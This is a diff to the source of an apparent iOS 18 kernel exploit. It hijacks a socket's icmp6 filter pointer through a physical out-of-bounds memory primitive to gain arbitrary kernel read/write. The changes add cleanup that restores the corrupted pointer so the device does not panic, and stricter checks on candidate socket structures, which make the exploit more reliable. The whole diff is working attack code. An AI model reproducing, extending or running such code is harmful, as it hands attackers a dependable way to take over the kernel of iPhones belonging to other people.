@@ -14,7 +14,8 @@
 #include <sys/uio.h>
 void IOSurfacePrefetchPages(IOSurfaceRef surface);
 
-#define FAILURE(c) {fflush(stdout); sleep(2); exit(c);}
+void darksword_restore_icmp6filt(void);
+#define FAILURE(c) {fflush(stdout); darksword_restore_icmp6filt(); sleep(2); exit(c);}
 #define PRINT_VAR(var) {printf(#var ": %#llx\n", var); fflush(stdout); sleep(2);}
 
 // iOS 18.0+ struct layouts.  Two independent sources agree:
@@ -490,6 +491,42 @@ void early_kwrite64(uint64_t where, uint64_t what)
 	early_kwrite32bytes(where, writeBuf);
 }
 
+/* ---------------------------------------------------------------------------
+ * Undo support for the icmp6 filter hijack.
+ *
+ * Pointing inp6_icmp6filt at another PCB is what turns the socket into an
+ * arbitrary read/write primitive, but the pointer is still owned by the
+ * socket: closing it frees a pointer that lives inside a different
+ * allocation, corrupts the zone freelist, and panics the phone a minute
+ * later (the 2026-12-12 13:16/13:25/13:29 panics are all "Kernel data abort"
+ * in kernel_task on a PAC-shaped far address).  Every path that stops using
+ * the primitive must therefore put the original 16 bytes back.
+ * ------------------------------------------------------------------------- */
+static mach_port_t gRestoreObject;
+static mach_vm_offset_t gRestoreSeek;
+static uint64_t gRestorePcbOff;
+static uint64_t gRestoreFilt[2];
+static int gRestoreValid;
+
+void darksword_restore_icmp6filt(void)
+{
+	if (!gRestoreValid) {
+		return;
+	}
+	gRestoreValid = 0;
+	void *buf = calloc(1, OOB_SIZE);
+	if (!buf) {
+		return;
+	}
+	physical_oob_read_mo_with_retry(gRestoreObject, gRestoreSeek, OOB_SIZE, OOB_OFFSET, buf);
+	*(uint64_t *)((uintptr_t)buf + gRestorePcbOff + OFFSET_ICMP6FILT) = gRestoreFilt[0];
+	*(uint64_t *)((uintptr_t)buf + gRestorePcbOff + OFFSET_ICMP6FILT + 8) = gRestoreFilt[1];
+	physical_oob_write_mo(gRestoreObject, gRestoreSeek, OOB_SIZE, OOB_OFFSET, buf);
+	free(buf);
+	printf("[+] icmp6filt restored\n");
+	fflush(stdout);
+}
+
 int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOffset, void *readBuffer, void *writeBuffer, NSMutableArray *targetInpGencntList, bool doRead)
 {
 	if (doRead) {
@@ -514,6 +551,14 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 		}
 		uint64_t sockPtr = *(uint64_t *)((uintptr_t)readBuffer + off + OFFSET_PCB_SOCKET);
 		if ((sockPtr & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+			continue;
+		}
+		/* inp_list linkage: a real PCB points into the kernel heap.  Random
+		 * page contents that happen to carry a plausible gencnt and socket
+		 * pointer almost never do, and every false positive we accept costs
+		 * a corrupted filter pointer (i.e. a later panic). */
+		uint64_t nextPcb = *(uint64_t *)((uintptr_t)readBuffer + off + 0x28);
+		if ((nextPcb & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
 			continue;
 		}
 		pcbStartOffset = off;
@@ -542,6 +587,10 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 			}
 			uint64_t sockPtr = *(uint64_t *)((uintptr_t)readBuffer + cand + OFFSET_PCB_SOCKET);
 			if ((sockPtr & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+				continue;
+			}
+			uint64_t nextPcb = *(uint64_t *)((uintptr_t)readBuffer + cand + 0x28);
+			if ((nextPcb & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
 				continue;
 			}
 			pcbStartOffset = cand;
@@ -604,6 +653,12 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 		*(uint64_t *)((uintptr_t)writeBuffer + pcbStartOffset + OFFSET_ICMP6FILT + 8) = 0;
 
 		printf("[+] Corrupting icmp6filter pointer...\n");
+		gRestoreObject = memoryObject;
+		gRestoreSeek = seekingOffset;
+		gRestorePcbOff = pcbStartOffset;
+		gRestoreFilt[0] = icmp6Filter;
+		gRestoreFilt[1] = *(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + OFFSET_ICMP6FILT + 8);
+		gRestoreValid = 1;
 		for (int corruptTry = 0; corruptTry < 4000; corruptTry++) {
 			physical_oob_write_mo(memoryObject, seekingOffset, OOB_SIZE, OOB_OFFSET, writeBuffer);
 			physical_oob_read_mo_with_retry(memoryObject, seekingOffset, OOB_SIZE, OOB_OFFSET, readBuffer);
@@ -633,6 +688,9 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 		}
 		else {
 			printf("[-] Failed to corrupt control_socket at idx: %u\n", controlSocketIdx);
+			/* Not our socket: put its filter back before moving on, or the
+			 * close() at process exit frees a foreign pointer. */
+			darksword_restore_icmp6filt();
 		}
 	}
 	return -1;
